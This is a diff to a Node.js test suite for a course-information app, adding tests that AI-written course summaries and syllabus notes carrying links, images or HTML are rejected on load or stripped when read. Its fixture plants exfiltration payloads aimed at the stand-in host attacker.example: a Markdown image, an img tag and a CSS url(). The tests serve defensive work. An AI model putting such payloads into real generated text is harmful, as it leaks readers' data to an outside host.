@@ -8,7 +8,7 @@
 import { after, before, describe, test } from 'node:test';
 import assert from 'node:assert/strict';
 import { execFileSync } from 'node:child_process';
-import { copyFile, mkdtemp, readFile, rm, symlink, writeFile } from 'node:fs/promises';
+import { copyFile, mkdir, mkdtemp, readFile, rm, symlink, writeFile } from 'node:fs/promises';
 import { tmpdir } from 'node:os';
 import path from 'node:path';
 import { PGlite } from '@electric-sql/pglite';
@@ -17,7 +17,7 @@ import { wrapPglite, type Db } from '../../lib/db/db.ts';
 import { migrate } from '../../lib/db/migrate.ts';
 import { seedUsersAndGroups, seedUserIds } from '../../lib/db/seed.ts';
 import {
-  DEFAULT_SOURCES, PUBLIC_CSVS, TABLE_SOURCES, loadAcademics, parseCsv, type LoadOptions, type TableCount,
+  DEFAULT_SOURCES, PUBLIC_CSVS, TABLE_SOURCES, loadAcademics, parseCsv, type LoadOptions, type RejectedAiRow, type TableCount,
 } from '../../lib/academics/load.ts';
 import { catalogLoaded, selectCourse, selectCourses } from '../../lib/academics/queries.ts';
 import { deleteAcademicsDataForUser } from '../../lib/academics/account.ts';
@@ -336,5 +336,61 @@ describe('data rules', () => {
       'id', 'course_id', 'user_id', 'professor_id', 'rating', 'body', 'term_taken', 'created_at', 'updated_at',
     ]);
     assert.deepEqual(of(TIPS), ['id', 'course_id', 'user_id', 'body', 'created_at']);
+  });
+});
+
+describe('AI-written text (SA-40)', () => {
+  /** A real course that has both an AI summary and syllabus facts, with an exfiltration attempt in each. */
+  const poisoned = () => {
+    const course = structuredClone(details.find((d) => d.insights && d.syllabus)!);
+    course.insights!.summary = '![x](https://attacker.example/a.png?d=summary) Good course.';
+    course.insights!.key_insights[0] += ' <img src=//attacker.example/b.png>';
+    course.syllabus!.exam_notes = 'In class. background:url(https://attacker.example/c.gif)';
+    return course;
+  };
+
+  test('the loader leaves out a summary or syllabus that holds a link, image or HTML, and says so', async () => {
+    const course = poisoned();
+    const appDir = await mkdtemp(path.join(tmpdir(), 'academics-poisoned-'));
+    temps.push(appDir);
+    await copyFile(path.join(appDataDir, 'courses.json'), path.join(appDir, 'courses.json'));
+    await mkdir(path.join(appDir, 'courses'));
+    for (const c of index) {
+      const file = path.join(appDir, 'courses', `${c.slug}.json`);
+      if (c.code === course.code) await writeFile(file, JSON.stringify(course));
+      else await symlink(path.join(appDataDir, 'courses', `${c.slug}.json`), file);
+    }
+    const rejected: RejectedAiRow[] = [];
+    try {
+      await loadAcademics(db, { ...sources, appDataDir: appDir, onRejected: (r) => rejected.push(r) });
+      assert.deepEqual(rejected.map((r) => [r.code, r.kind]), [[course.code, 'insights'], [course.code, 'syllabus']]);
+      assert.match(rejected[0].flags.join("\n"), /summary: Markdown image, Markdown link, URL/);
+      assert.match(rejected[0].flags.join('\n'), /key_insights\[0\]: URL, HTML tag/);
+      assert.match(rejected[1].flags.join('\n'), /exam_notes: URL, CSS url\(\)/);
+      const page = await selectCourse(db, course.slug);
+      assert.equal(page?.insights, null);
+      assert.equal(page?.syllabus, null);
+      assert.equal(page?.has_insights, false);
+      assert.doesNotMatch(JSON.stringify(await selectCourses(db)), /attacker/);
+    } finally {
+      await loadAcademics(db, sources);
+    }
+    assert.deepEqual(await selectCourse(db, course.slug), details.find((d) => d.code === course.code));
+  });
+
+  test('a poisoned row that reaches the table some other way is cleaned when the page reads it', async () => {
+    const course = poisoned();
+    const id = await courseId(course.code);
+    try {
+      await db.query('update academics_comment_insights set insights = $1::jsonb where course_id = $2', [JSON.stringify(course.insights), id]);
+      await db.query('update academics_syllabus_facts set facts = $1::jsonb where course_id = $2', [JSON.stringify(course.syllabus), id]);
+      const page = await selectCourse(db, course.slug);
+      assert.equal(page?.insights?.summary, 'Good course.');
+      assert.ok(page?.insights?.key_insights[0].startsWith(course.insights!.key_insights[0].split(' <img')[0]));
+      assert.equal(page?.syllabus?.exam_notes, 'In class. background:');
+      assert.doesNotMatch(JSON.stringify(page), /attacker|<img|url\(/);
+    } finally {
+      await loadAcademics(db, sources);
+    }
   });
 });
